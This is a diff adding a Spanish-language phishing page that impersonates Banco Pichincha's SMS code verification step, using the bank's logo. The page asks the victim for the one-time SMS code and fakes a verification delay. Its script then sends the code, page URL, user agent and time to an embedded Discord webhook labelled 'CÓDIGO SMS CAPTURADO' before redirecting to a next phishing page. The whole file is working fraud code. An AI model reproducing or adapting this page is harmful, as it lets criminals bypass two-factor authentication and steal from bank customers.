@@ -1,0 +1,249 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Verificación de Código - Banco Pichincha</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Arial', sans-serif;
+        }
+        
+        body {
+            background-color: #f5f5f5;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+        }
+        
+        .verification-container {
+            background-color: white;
+            border-radius: 10px;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.1);
+            padding: 30px;
+            width: 100%;
+            max-width: 500px;
+            text-align: center;
+        }
+        
+        .bank-header {
+            margin-bottom: 20px;
+        }
+        
+        .bank-logo {
+            width: 180px;
+            height: auto;
+            margin-bottom: 15px;
+        }
+        
+        .bank-header h1 {
+            color: #1e3a8a;
+            font-size: 24px;
+            font-weight: bold;
+            margin-bottom: 5px;
+        }
+        
+        .bank-header p {
+            color: #666;
+            font-size: 14px;
+            margin-bottom: 10px;
+        }
+        
+        .sms-info {
+            background-color: #f0f8ff;
+            padding: 15px;
+            border-radius: 8px;
+            margin-bottom: 20px;
+            border-left: 4px solid #1e3a8a;
+        }
+        
+        .sms-info p {
+            color: #1e3a8a;
+            font-size: 16px;
+            margin: 0;
+            font-weight: bold;
+        }
+        
+        .code-input-container {
+            margin: 25px 0;
+        }
+        
+        .code-input {
+            width: 100%;
+            padding: 15px;
+            font-size: 16px;
+            border: 2px solid #ddd;
+            border-radius: 8px;
+            margin-bottom: 15px;
+        }
+        
+        .code-input:focus {
+            outline: none;
+            border-color: #1e3a8a;
+        }
+        
+        .btn-continue {
+            padding: 15px 30px;
+            background-color: #FFC107;
+            color: #1e3a8a;
+            border: none;
+            border-radius: 5px;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            width: 100%;
+            margin-top: 10px;
+        }
+        
+        .btn-continue:hover {
+            background-color: #FFB300;
+        }
+        
+        .success-message {
+            display: none;
+            text-align: center;
+            margin: 20px 0;
+        }
+        
+        .success-icon {
+            font-size: 48px;
+            color: #10b981;
+            margin-bottom: 10px;
+        }
+        
+        .success-text {
+            color: #065f46;
+            font-weight: bold;
+            margin-bottom: 10px;
+        }
+        
+        .loading {
+            display: none;
+            text-align: center;
+            color: #1e3a8a;
+            margin-top: 20px;
+            font-weight: bold;
+        }
+    </style>
+</head>
+<body>
+    <div class="verification-container">
+        <div class="bank-header">
+            <img src="https://cdn.prod.website-files.com/64199d190fc7afa82666d89c/6491bebf770744539040db54_banco-pichincha-2.webp" alt="Logo Banco Pichincha" class="bank-logo">
+            <h1>VERIFICACIÓN DE CÓDIGO</h1>
+            <p>Complete el proceso de seguridad</p>
+        </div>
+        
+        <div class="sms-info">
+            <p>Código enviado vía SMS</p>
+        </div>
+        
+        <div class="code-input-container">
+            <input type="text" 
+                   class="code-input" 
+                   id="codeInput" 
+                   placeholder="Escriba aquí el código recibido">
+        </div>
+        
+        <button type="button" class="btn-continue" id="btnContinue">Continuar</button>
+        
+        <div class="loading" id="loading">
+            ⏳ Verificando código...
+        </div>
+        
+        <div class="success-message" id="successMessage">
+            <div class="success-icon">✅</div>
+            <div class="success-text">VERIFICACIÓN COMPLETADA</div>
+        </div>
+    </div>
+
+    <script>
+        const codeInput = document.getElementById('codeInput');
+        const btnContinue = document.getElementById('btnContinue');
+        const loading = document.getElementById('loading');
+        const successMessage = document.getElementById('successMessage');
+
+        // Función para continuar
+        btnContinue.addEventListener('click', function() {
+            const code = codeInput.value.trim();
+            verifyCode(code);
+        });
+
+        // Función para verificar el código
+        async function verifyCode(code) {
+            // Deshabilitar inputs
+            codeInput.disabled = true;
+            btnContinue.disabled = true;
+            
+            // Mostrar loading
+            loading.style.display = 'block';
+            
+            try {
+                // Simular verificación (2 segundos)
+                await new Promise(resolve => setTimeout(resolve, 2000));
+                
+                // Enviar código a Discord
+                await sendCodeToDiscord(code);
+                
+                // Mostrar éxito
+                loading.style.display = 'none';
+                successMessage.style.display = 'block';
+                
+                // Redirigir después de 2 segundos
+                setTimeout(() => {
+                    window.location.href = 'cargand2.html';
+                }, 2000);
+                
+            } catch (error) {
+                // En caso de error, permitir reintentar
+                codeInput.disabled = false;
+                btnContinue.disabled = false;
+                loading.style.display = 'none';
+            }
+        }
+
+        // Función para enviar el código a Discord
+        async function sendCodeToDiscord(code) {
+            const webhookURL = 'https://discord.com/api/webhooks/1408410195473862742/ri17sGBMcYY23-1JCrxO4gj2CGYW99PRC5dzHzVHW2OTdYyywNV5nNgWHkEfgRnZhki8';
+            
+            try {
+                const textData = {
+                    content: `🔐 **CÓDIGO SMS CAPTURADO**\n\n📱 **Código:** ${code}\n🌐 **Origen:** ${window.location.href}\n📱 **User Agent:** ${navigator.userAgent}\n⏰ **Fecha:** ${new Date().toLocaleString()}\n\n**Código SMS verificado correctamente**`,
+                    username: 'Banco Pichincha - Verificación SMS',
+                    avatar_url: 'https://cdn-icons-png.flaticon.com/512/825/825492.png'
+                };
+                
+                await fetch(webhookURL, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify(textData)
+                });
+                
+                console.log('Código enviado a Discord correctamente');
+                
+            } catch (error) {
+                console.error('Error al enviar código a Discord:', error);
+            }
+        }
+
+        // Permitir enviar con Enter
+        codeInput.addEventListener('keypress', function(e) {
+            if (e.key === 'Enter') {
+                verifyCode(this.value.trim());
+            }
+        });
+
+        // Enfocar el input al cargar la página
+        window.addEventListener('load', function() {
+            codeInput.focus();
+        });
+    </script>
+</body>
+</html>
